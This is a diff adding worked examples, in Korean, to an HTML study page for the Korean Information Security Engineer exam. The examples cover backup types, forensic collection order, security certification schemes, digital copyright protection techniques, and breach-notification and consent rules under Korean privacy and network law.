+<figcaption>증분과 차등은 복원에 필요한 묶음 수가 달라요</figcaption>
+<pre class="run" data-tool="일요일 전체 백업, 월 ~ 수요일 매일 변경분 10GB">증분   : 일(전체) + 월(10GB) + 화(10GB) + 수(10GB)   복원에 4묶음
+차등   : 일(전체) + 월(10GB) + 화(20GB) + 수(30GB)   복원에 2묶음(일 + 수)</pre>
+<table class="grid"><thead><tr><th></th><th>백업 때 저장량(월~수)</th><th>수요일 복원</th></tr></thead><tbody><tr><td>증분</td><td>10 + 10 + 10 = 30GB</td><td>전체 + 월 + 화 + 수, 4묶음</td></tr><tr><td>차등</td><td>10 + 20 + 30 = 60GB</td><td>전체 + 수, 2묶음</td></tr></tbody></table>
+<p>증분은 직전 백업 이후 변경분만 담아서 백업이 빠르고 작지만 복원이 길어요. 차등은 마지막 전체 백업 이후의 누적 변경분이라서 날이 갈수록 커지지만 복원 때는 전체와 마지막 차등만 있으면 돼요.</p>
+</figure>
+<figure class="ex">
+<figcaption>포렌식 수집은 휘발성이 높은 것부터</figcaption>
+<ol class="steps">
+<li>레지스터와 캐시(전원이 꺼지면 즉시 사라져요)</li>
+<li>메모리와 프로세스 목록, 네트워크 연결 상태</li>
+<li>디스크(임시 파일, 스왑 포함)</li>
+<li>원격 로그와 백업 매체, 문서 보관본</li>
+</ol>
+<p>전원을 끄기 전에 메모리와 연결 상태부터 뜨고 디스크는 복제해서 분석해요. 원본은 쓰기 방지 장치로 지키고 복제본의 해시 값을 원본과 비교해 무결성을 증명해요. 증거를 넘길 때마다 누가, 언제, 무엇을 받았는지 적은 기록이 연계 보관성(chain of custody)이에요.</p>
+</figure>
 
 <h3>인증제도</h3>
 <div class="tbl"><table>
@@ -489,6 +1241,18 @@
 <tr><th>클라우드 보안인증(CSAP)</th><td>클라우드컴퓨팅법 제23조에 따라 클라우드 서비스의 보안 수준을 평가해요. 유효기간 5년에 매년 사후평가</td></tr>
 <tr><th>주요정보통신기반시설</th><td>정보통신기반보호법. 중앙행정기관의 장이 지정하고 관리기관이 정기적으로 취약점을 분석, 평가해요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>상황에 맞는 인증 고르기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황</th><th>알맞은 제도</th></tr></thead>
+<tbody>
+<tr><td>쇼핑몰이 회사 전체의 정보보호 관리 수준을 인증받고 싶다</td><td class="hit">ISMS(개인정보까지 하면 ISMS-P)</td></tr>
+<tr><td>방화벽 제품의 보안 기능을 국제 기준으로 평가받고 싶다</td><td class="hit">CC(공통평가기준, EAL1 ~ EAL7)</td></tr>
+<tr><td>암호 모듈이 안전하게 구현됐는지 검증받고 싶다</td><td class="hit">KCMVP</td></tr>
+<tr><td>공공기관에 클라우드 서비스를 납품하려 한다</td><td class="hit">CSAP</td></tr>
+</tbody></table></div>
+<p>ISMS 인증은 유효기간이 3년이고 매년 사후심사를 받아요. 개인정보 보호 인증은 3년, CSAP는 5년이에요.</p>
+</figure>
 <ul>
 <li>ISO/IEC 27001은 정보보호 관리체계의 국제 표준이고 27002는 통제 지침, 27005는 위험 관리예요.</li>
 </ul>
@@ -505,12 +1269,24 @@
 <section id="k10">
 <h2>윤리와 법규</h2>
 <p class="where">출제기준 5과목 정보보안관리 및 법규, 정보보호 관련 윤리 및 법규(정보보안 윤리, 정보보호 관련 법제, 개인정보보호 관련 법제)</p>
+<p class="gist">법규 문제는 <b>사건이 벌어진 시각에서 몇 시간 안에 어디에 알리는가</b>로 나와요. 개인정보 유출은 72시간, 정보통신서비스의 침해사고 신고는 24시간이에요.</p>
 <p>법 조문은 2026-12-10에 국가법령정보센터(law.go.kr)에서 읽은 현행 본문 기준이에요. 법은 자주 바뀌니 시험 직전에 다시 확인해요.</p>
+
 <h3>윤리</h3>
 <ul>
 <li>사이버 윤리는 저작권 침해, 유해 정보 유통, 사이버 폭력, 사이버 사기 같은 행위를 다뤄요. 디지털 저작권 보호 기술에는 DRM, 워터마킹(저작권자 표시), 핑거프린팅(구매자별 표시로 유통 경로 추적)이 있어요.</li>
 <li>개인정보를 처리하거나 처리했던 사람은 거짓이나 부정한 방법으로 개인정보를 취득하거나, 업무상 알게 된 개인정보를 누설하거나, 권한 없이 이용, 훼손, 변경, 위조, 유출해서는 안 돼요(개인정보보호법 제59조).</li>
 </ul>
+<figure class="ex">
+<figcaption>디지털 저작권 보호 기술을 상황으로 구분하기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황</th><th>기술</th></tr></thead>
+<tbody>
+<tr><td>영상 파일을 재생하려면 라이선스 서버의 인증이 필요하다</td><td class="hit">DRM</td></tr>
+<tr><td>이미지 안에 저작권자 표시를 숨겨 넣었다</td><td class="hit">워터마킹</td></tr>
+<tr><td>구매자마다 다른 표시를 넣어서 유출된 파일의 구매자를 알아낸다</td><td class="hit">핑거프린팅</td></tr>
+</tbody></table></div>
+</figure>
 
 <h3>개인정보보호법</h3>
 <div class="tbl"><table>
@@ -531,6 +1307,39 @@
 <tr><th>제39조</th><td>고의 또는 중대한 과실로 유출되면 법원이 손해액의 5배를 넘지 않는 범위에서 배상액을 정할 수 있어요</td></tr>
 <tr><th>제64조의2</th><td>과징금은 전체 매출액의 3% 이하예요. 반복 위반 등은 10% 이하예요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>유출 사고에서 시각을 더해 마감 구하기</figcaption>
+<ol class="steps">
+<li>12월 10일 14:00에 유출을 알았어요.</li>
+<li>72시간은 3일이라서 통지와 신고 마감은 12월 13일 14:00예요.</li>
+</ol>
+<p>"알게 된 때부터" 시각까지 그대로 세어요. 밤 11시에 알았다면 사흘 뒤 밤 11시가 마감이에요.</p>
+</figure>
+<figure class="ex">
+<figcaption>상황별로 통지와 신고가 필요한지 따지기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황 (12-10 14:00에 알게 됨)</th><th>정보주체 통지</th><th>보호위원회, KISA 신고</th></tr></thead>
+<tbody>
+<tr><td>직원 실수로 이름과 이메일 500명분이 잘못 발송됐다</td><td class="hit">72시간 이내(12-13 14:00)</td><td>해당 없음(1천명 미만이고 민감정보, 고유식별정보가 아니며 외부 불법 접근도 아님)</td></tr>
+<tr><td>직원 실수로 이름과 이메일 2천명분이 유출됐다</td><td class="hit">72시간 이내</td><td class="hit">72시간 이내(1천명 이상)</td></tr>
+<tr><td>건강 정보(민감정보) 30명분이 유출됐다</td><td class="hit">72시간 이내</td><td class="hit">72시간 이내(민감정보)</td></tr>
+<tr><td>주민등록번호(고유식별정보) 10명분이 유출됐다</td><td class="hit">72시간 이내</td><td class="hit">72시간 이내(고유식별정보)</td></tr>
+<tr><td>해커가 외부에서 불법 접근해 20명분 개인정보를 가져갔다</td><td class="hit">72시간 이내</td><td class="hit">72시간 이내(외부의 불법 접근)</td></tr>
+</tbody></table></div>
+<p>통지는 모든 유출에 해당해요. 신고는 네 경우 중 하나(1천명 이상, 민감정보, 고유식별정보, 외부의 불법 접근)에 해당할 때예요. 첫 줄만 신고 대상이 아니에요.</p>
+</figure>
+<figure class="ex">
+<figcaption>처리 전에 받아야 할 동의를 상황으로 묻기</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황</th><th>필요한 것</th><th>조문</th></tr></thead>
+<tbody>
+<tr><td>만 13세 아동이 회원 가입을 한다</td><td class="hit">법정대리인의 동의</td><td>제22조의2(만 14세 미만)</td></tr>
+<tr><td>건강 정보를 처리하려 한다</td><td class="hit">다른 동의와 별도로 동의</td><td>제23조(민감정보)</td></tr>
+<tr><td>회원 가입 때 주민등록번호를 받으려 한다</td><td class="hit">법령 근거가 있어야 하고 암호화 보관, 주민번호 없이 가입하는 방법도 제공</td><td>제24조의2</td></tr>
+<tr><td>탈퇴한 회원의 정보가 더 필요 없다</td><td class="hit">지체 없이 파기(복구 안 되게)</td><td>제21조</td></tr>
+</tbody></table></div>
+<p>유출로 피해가 났을 때 고의나 중대한 과실이면 법원이 손해액의 5배를 넘지 않는 범위에서 배상액을 정할 수 있어요(제39조). 과징금은 전체 매출액의 3% 이하이고 반복 위반 등은 10% 이하예요(제64조의2).</p>
+</figure>
 <ul>
 <li>가명정보는 통계 작성, 과학적 연구, 공익적 기록 보존을 위해 동의 없이 처리할 수 있어요(제28조의2).</li>
 </ul>
@@ -549,6 +1358,36 @@
 <tr><th>전자서명법 제2조, 제3조</th><td>전자서명은 서명자 신원과 서명했다는 사실을 나타내는 전자적 정보예요. 전자적 형태라는 이유만으로 서명의 효력이 부인되지 않아요</td></tr>
 <tr><th>정보보호산업법 제13조</th><td>정보보호 공시. 일정 기준 이상의 사업자가 정보보호 투자와 인력 현황을 공개해요</td></tr>
 </tbody></table></div>
+<figure class="ex">
+<figcaption>침해사고는 24시간이에요</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황 (12-10 14:00에 알게 됨)</th><th>마감과 신고처</th></tr></thead>
+<tbody>
+<tr><td>쇼핑몰 서비스가 DDoS 공격으로 멈췄다(정보통신서비스 제공자)</td><td class="hit">12-11 14:00까지, 과학기술정보통신부장관 또는 한국인터넷진흥원(제48조의3)</td></tr>
+<tr><td>같은 사고에서 외부 침입으로 개인정보 20명분이 유출됐다</td><td class="hit">침해사고 신고는 24시간, 개인정보 유출의 통지와 신고는 72시간(12-13 14:00)</td></tr>
+</tbody></table></div>
+<p>한 사건이 두 법에 걸릴 수 있어요. 침해사고를 알리는 것은 24시간이고 개인정보가 새면 별도로 72시간 안에 정보주체에게 알리고 신고해요.</p>
+</figure>
+<figure class="ex">
+<figcaption>광고성 정보 발송 시각과 동의</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>상황</th><th>가능 여부</th></tr></thead>
+<tbody>
+<tr><td>사전 동의한 수신자에게 오후 3시에 광고 문자</td><td class="hit">가능</td></tr>
+<tr><td>사전 동의한 수신자에게 밤 10시에 광고 문자</td><td class="hit">별도 동의가 있어야 가능(밤 9시부터 다음 날 아침 8시까지)</td></tr>
+<tr><td>동의 없이 영리 목적 광고 문자</td><td class="hit">불가(명시적 사전 동의, 제50조)</td></tr>
+</tbody></table></div>
+</figure>
+<figure class="ex">
+<figcaption>인증의 유효기간은 법마다 달라요</figcaption>
+<div class="tbl"><table>
+<thead><tr><th>인증</th><th>유효기간</th><th>근거</th></tr></thead>
+<tbody>
+<tr><td>ISMS</td><td class="hit">3년(매년 사후심사)</td><td>정보통신망법 제47조</td></tr>
+<tr><td>개인정보 보호 인증</td><td class="hit">3년</td><td>개인정보보호법 제32조의2</td></tr>
+<tr><td>CSAP</td><td class="hit">5년(매년 사후평가)</td><td>클라우드컴퓨팅법 제23조</td></tr>
+</tbody></table></div>
+</figure>
 <div class="mix"><h4>헷갈리는 것</h4>
 <ul>
 <li>정보통신망법의 침해사고 신고는 24시간, 개인정보보호법의 유출 통지와 신고는 72시간이에요.</li>
@@ -563,6 +1402,7 @@
 </main>
 </div>
 <!-- 출제기준 출처: KCA 정보보안기사 필기 출제기준(적용 2027.1.1 ~ 2029.12.31) 파일 kca-info-security-engineer-2027-syllabus.pdf 와 KCA 안내 https://www.cq.or.kr/qh_quagm01_020.do , 2026-12-10 확인. 필기는 시스템보안, 네트워크보안, 어플리케이션보안, 정보보안일반, 정보보안관리 및 법규 5과목에 과목당 20문항 2시간 30분이고 매 과목 40점 이상에 평균 60점 이상이 합격이에요. 법 조문은 같은 날 국가법령정보센터(law.go.kr) 현행 본문을 읽어서 썼어요. 클라우드 보안인증 유효기간은 isms-p.or.kr 안내, OWASP Top 10:2025는 owasp.org 에서 확인했어요. ISMS-P 인증기준 항목 수는 공식 페이지에서 확인하지 못해서 적지 않았어요. -->
+<script src="../../frame/notes.js" defer></script>
 <script src="../../frame/last.js" defer></script>
 <script src="../../../hub/back.js" data-cat="study" defer></script>
 </body>
